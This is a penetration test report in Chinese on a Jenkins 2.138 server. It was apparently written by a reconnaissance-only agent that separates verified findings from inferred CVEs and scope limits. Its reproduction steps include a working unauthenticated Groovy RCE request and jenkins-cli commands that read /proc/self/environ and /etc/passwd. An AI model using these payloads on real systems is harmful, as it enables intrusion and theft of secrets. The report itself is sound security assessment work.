@@ -1,0 +1,50 @@
+## 渗透测试报告 — jenkins:8080
+
+**结论摘要**：已确认目标为 **Jenkins 2.138（运行于 Jetty 9.4.z-SNAPSHOT）**，HTTP 200 匿名可访问，且启用了 CLI 端口通告。按版本比对，**CVE-2018-1000861（未授权 RCE）与 CVE-2024-23897（CLI 任意文件读取）在影响范围内，但本次任务未授予 verify 能力，两项均无法实测验证**，故只给出推断结论与复现步骤，不作为已确认漏洞。
+
+---
+
+### 一、已验证（有原始响应支撑）
+
+| 项 | 证据 |
+|---|---|
+| 端口/服务 | `nmap_scan`：`8080/tcp open http`，服务指纹 `Jetty 9.4.z-SNAPSHOT` |
+| HTTP 状态 | `HTTP/1.1 200 OK`，`Server: Jetty(9.4.z-SNAPSHOT)` |
+| 组件与版本 | 响应头 `X-Jenkins: 2.138`、`X-Hudson: 1.395`、`X-Hudson-Theme: default` |
+| 会话机制 | `Set-Cookie: JSESSIONID.12bc32e5=...;Path=/;HttpOnly` |
+| 安全响应头 | `X-Content-Type-Options: nosniff`、`Referrer-Policy: same-origin`（无 CSP） |
+| CLI 暴露面 | 响应头 `X-Jenkins-CLI-Port: 50000`、`X-Jenkins-CLI2-Port: 500…`（截断），说明 Jenkins CLI 端口已配置 |
+| 匿名可访问 | 未携带任何凭据即返回 200 主页面（登录/权限状态未进一步枚举，见"未覆盖"） |
+
+### 二、推断（有依据但未证实）
+
+1. **CVE-2018-1000861 — 未授权 RCE（高危，推断受影响）**
+   - 依据：本地知识库 `jenkins__CVE-2018-1000861` —— 影响 Jenkins ≤2.153 / LTS ≤2.138.3；目标为 **2.138**，落在影响范围内。该知识库条目给出的环境搭建即为 "Jenkins 2.138"，与目标版本完全一致。
+   - 复现步骤（**本次未执行**，需 verify 授权）：
+     ```
+     GET http://jenkins:8080/securityRealm/user/admin/descriptorByName/org.jenkinsci.plugins.scriptsecurity.sandbox.groovy.SecureGroovyScript/checkScript?sandbox=true&value=public+class+x{public x(){"id".execute()}}
+     ```
+     判据：命令在服务器执行（如回连/文件创建）。参考 orangetw POC。
+2. **CVE-2024-23897 — CLI 任意文件读取（高危，推断受影响）**
+   - 依据：知识库 `jenkins__CVE-2024-23897` —— 影响 Jenkins ≤2.441；目标 2.138 在范围内，且响应头确认 CLI 端口已启用（该漏洞依赖 CLI 接口）。
+   - 复现步骤（**本次未执行**）：
+     ```
+     java -jar jenkins-cli.jar -s http://jenkins:8080/ -http help 1 "@/proc/self/environ"
+     java -jar jenkins-cli.jar -s http://jenkins:8080/ -http connect-node "@/etc/passwd"
+     ```
+3. **CVE-2017-1000353 — 排除**：仅影响 Jenkins ≤2.56，目标 2.138 明确不在范围内（版本比对即为排除证据，未浪费验证调用）。
+
+### 三、无法验证及原因
+
+| 项 | 原因 |
+|---|---|
+| 上述 CVE 的实测验证 | `cve_check` 返回 `CAPABILITY_NOT_GRANTED: 能力 verify 未授予（当前仅 recon）` —— 本任务只授予侦察能力 |
+| 在线 CVE 情报核对 | `intel_lookup` 返回 `TOOL_NOT_AUTHORIZED`（未在授权范围内） |
+| 登录页、/script、/manage、/api/json 等端点枚举 | `http_probe` 返回 `PHASE_BUDGET_EXHAUSTED: explore 账配额已耗尽` |
+| TCP 50000（CLI 端口）连通性 | 超出本任务授权范围（仅 8080），未扫描 |
+| 认证绕过 / 弱口令 / 脚本控制台 | 属动态利用，需 verify 能力，未执行 |
+
+### 四、未覆盖项（不计入"无漏洞"）
+
+- 所有版本级推断漏洞均**未实测**；插件层面（`X-Jenkins: 2.138` 对应的插件集）未做插件枚举；未做认证尝试。
+- **下一步建议**：授予 verify 能力后，优先跑 `cve_check CVE-2018-1000861`（未授权 RCE，价值最高），其次是 `CVE-2024-23897`。
